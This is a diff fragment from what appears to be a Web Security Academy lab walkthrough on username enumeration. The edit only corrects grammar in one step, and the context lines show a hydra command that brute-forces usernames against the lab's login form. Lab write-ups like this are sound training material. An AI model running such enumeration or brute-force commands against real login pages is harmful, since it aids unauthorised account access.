@@ -26,7 +26,7 @@
         hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
         ```
 
-    4. Sumbit invalid password.
+    4. Sumbit an invalid password.
 
     5. Observe the page response and notice *"Invalid password"*.
 
